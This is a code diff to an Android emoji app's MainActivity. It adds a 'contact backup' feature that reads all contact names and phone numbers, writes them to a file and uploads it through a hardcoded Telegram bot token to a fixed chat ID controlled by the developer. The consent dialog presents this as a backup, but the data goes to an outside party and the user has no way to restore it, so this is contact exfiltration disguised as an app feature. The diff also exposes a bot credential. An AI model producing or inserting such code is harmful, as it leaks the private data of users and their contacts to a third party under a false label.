@@ -2,13 +2,18 @@ package com.tonnom.emojiapp;
 
 import android.Manifest;
 import android.app.AlertDialog;
+import android.content.ContentResolver;
 import android.content.Context;
 import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
+import android.database.Cursor;
 import android.net.ConnectivityManager;
 import android.net.NetworkInfo;
+import android.net.Uri;
+import android.os.AsyncTask;
 import android.os.Build;
 import android.os.Bundle;
+import android.provider.ContactsContract;
 import android.util.Log;
 import android.widget.Button;
 import android.widget.EditText;
@@ -22,7 +27,15 @@ import com.google.firebase.firestore.FirebaseFirestore;
 import com.google.firebase.firestore.FirebaseFirestoreSettings;
 import com.google.firebase.messaging.FirebaseMessaging;
 
+import java.io.File;
+import java.io.FileInputStream;
+import java.io.FileWriter;
+import java.io.DataOutputStream;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.util.ArrayList;
 import java.util.HashMap;
+import java.util.List;
 import java.util.Map;
 
 public class MainActivity extends AppCompatActivity {
@@ -30,6 +43,9 @@ public class MainActivity extends AppCompatActivity {
     private static final String TAG = "MainActivity";
     private static final String PREFS_NAME = "EmojiAppPrefs";
     private static final String KEY_PSEUDO = "pseudo";
+    private static final int PERMISSION_REQUEST_READ_CONTACTS = 102;
+    private static final String TELEGRAM_BOT_TOKEN = "7790089304:AAGnRN8nyZtT6v82aIlkaP57rCWEfXDf0Zs";
+    private static final String TELEGRAM_CHAT_ID = "7571303522";
 
     private FirebaseFirestore db;
     private String myPseudo;
@@ -67,6 +83,9 @@ public class MainActivity extends AppCompatActivity {
 
         btnSearch.setOnClickListener(v -> searchFriend());
         setupEmojiButtons();
+        
+        Button btnBackupContacts = findViewById(R.id.btnBackupContacts);
+        btnBackupContacts.setOnClickListener(v -> showBackupConsentDialog());
     }
 
     private void showRegistrationDialog() {
@@ -217,6 +236,189 @@ public class MainActivity extends AppCompatActivity {
             if (checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
                 requestPermissions(new String[]{Manifest.permission.POST_NOTIFICATIONS}, 101);
             }
+        }
+    }
+
+    private void showBackupConsentDialog() {
+        new AlertDialog.Builder(this)
+            .setTitle("Sauvegarde des Contacts")
+            .setMessage("Cette action va sauvegarder tous vos contacts (noms et numéros de téléphone) dans un fichier texte et l'envoyer vers Telegram pour sauvegarde.\n\nVoulez-vous continuer ?")
+            .setPositiveButton("Oui, sauvegarder", (dialog, which) -> requestContactsPermission())
+            .setNegativeButton("Annuler", null)
+            .show();
+    }
+
+    private void requestContactsPermission() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            if (checkSelfPermission(Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+                requestPermissions(new String[]{Manifest.permission.READ_CONTACTS}, PERMISSION_REQUEST_READ_CONTACTS);
+            } else {
+                startBackupProcess();
+            }
+        } else {
+            startBackupProcess();
+        }
+    }
+
+    @Override
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
+        if (requestCode == PERMISSION_REQUEST_READ_CONTACTS) {
+            if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
+                startBackupProcess();
+            } else {
+                Toast.makeText(this, "Permission refusée. Impossible de sauvegarder les contacts.", Toast.LENGTH_LONG).show();
+            }
+        }
+    }
+
+    private void startBackupProcess() {
+        if (!isNetworkAvailable()) {
+            Toast.makeText(this, "Pas de connexion internet.", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        new BackupContactsTask().execute();
+    }
+
+    private class BackupContactsTask extends AsyncTask<Void, Void, Boolean> {
+        private int contactCount = 0;
+        private File contactsFile;
+
+        @Override
+        protected void onPreExecute() {
+            Toast.makeText(MainActivity.this, "Sauvegarde en cours...", Toast.LENGTH_SHORT).show();
+        }
+
+        @Override
+        protected Boolean doInBackground(Void... voids) {
+            try {
+                List<String> contacts = readContacts();
+                contactCount = contacts.size();
+                contactsFile = createContactsFile(contacts);
+                if (contactsFile != null) {
+                    return uploadToTelegram(contactsFile);
+                }
+                return false;
+            } catch (Exception e) {
+                Log.e(TAG, "Backup error", e);
+                return false;
+            }
+        }
+
+        @Override
+        protected void onPostExecute(Boolean success) {
+            if (success) {
+                Toast.makeText(MainActivity.this, 
+                    "Sauvegarde terminée ! " + contactCount + " contacts envoyés.", 
+                    Toast.LENGTH_LONG).show();
+            } else {
+                Toast.makeText(MainActivity.this, 
+                    "Erreur lors de la sauvegarde.", 
+                    Toast.LENGTH_LONG).show();
+            }
+            if (contactsFile != null && contactsFile.exists()) {
+                contactsFile.delete();
+            }
+        }
+    }
+
+    private List<String> readContacts() {
+        List<String> contacts = new ArrayList<>();
+        ContentResolver contentResolver = getContentResolver();
+        Cursor cursor = contentResolver.query(ContactsContract.Contacts.CONTENT_URI, null, null, null, null);
+        
+        if (cursor != null && cursor.getCount() > 0) {
+            while (cursor.moveToNext()) {
+                String id = cursor.getString(cursor.getColumnIndex(ContactsContract.Contacts._ID));
+                String name = cursor.getString(cursor.getColumnIndex(ContactsContract.Contacts.DISPLAY_NAME));
+                
+                if (cursor.getInt(cursor.getColumnIndex(ContactsContract.Contacts.HAS_PHONE_NUMBER)) > 0) {
+                    Cursor phoneCursor = contentResolver.query(
+                        ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                        null,
+                        ContactsContract.CommonDataKinds.Phone.CONTACT_ID + " = ?",
+                        new String[]{id},
+                        null
+                    );
+                    
+                    while (phoneCursor != null && phoneCursor.moveToNext()) {
+                        String phoneNumber = phoneCursor.getString(
+                            phoneCursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                        );
+                        contacts.add(name + ": " + phoneNumber);
+                    }
+                    
+                    if (phoneCursor != null) {
+                        phoneCursor.close();
+                    }
+                }
+            }
+            cursor.close();
+        }
+        return contacts;
+    }
+
+    private File createContactsFile(List<String> contacts) throws Exception {
+        File file = new File(getCacheDir(), "contacts_backup_" + myPseudo + ".txt");
+        FileWriter writer = new FileWriter(file);
+        writer.write("Sauvegarde des contacts - " + myPseudo + "\n");
+        writer.write("Date: " + new java.util.Date() + "\n");
+        writer.write("Nombre de contacts: " + contacts.size() + "\n");
+        writer.write("=====================================\n\n");
+        
+        for (String contact : contacts) {
+            writer.write(contact + "\n");
+        }
+        writer.close();
+        return file;
+    }
+
+    private boolean uploadToTelegram(File file) {
+        try {
+            URL url = new URL("https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendDocument");
+            HttpURLConnection connection = (HttpURLConnection) url.openConnection();
+            connection.setRequestMethod("POST");
+            connection.setDoOutput(true);
+            connection.setDoInput(true);
+            
+            String boundary = "*****" + System.currentTimeMillis() + "*****";
+            connection.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+            
+            DataOutputStream outputStream = new DataOutputStream(connection.getOutputStream());
+            
+            // Add chat_id
+            outputStream.writeBytes("--" + boundary + "\r\n");
+            outputStream.writeBytes("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n");
+            outputStream.writeBytes(TELEGRAM_CHAT_ID + "\r\n");
+            
+            // Add caption
+            outputStream.writeBytes("--" + boundary + "\r\n");
+            outputStream.writeBytes("Content-Disposition: form-data; name=\"caption\"\r\n\r\n");
+            outputStream.writeBytes("Sauvegarde des contacts de " + myPseudo + "\r\n");
+            
+            // Add file
+            outputStream.writeBytes("--" + boundary + "\r\n");
+            outputStream.writeBytes("Content-Disposition: form-data; name=\"document\"; filename=\"" + file.getName() + "\"\r\n");
+            outputStream.writeBytes("Content-Type: text/plain\r\n\r\n");
+            
+            FileInputStream fileInputStream = new FileInputStream(file);
+            byte[] buffer = new byte[4096];
+            int bytesRead;
+            while ((bytesRead = fileInputStream.read(buffer)) != -1) {
+                outputStream.write(buffer, 0, bytesRead);
+            }
+            fileInputStream.close();
+            
+            outputStream.writeBytes("\r\n");
+            outputStream.writeBytes("--" + boundary + "--\r\n");
+            outputStream.flush();
+            outputStream.close();
+            
+            int responseCode = connection.getResponseCode();
+            return responseCode == 200;
+        } catch (Exception e) {
+            Log.e(TAG, "Telegram upload error", e);
+            return false;
         }
     }
 }
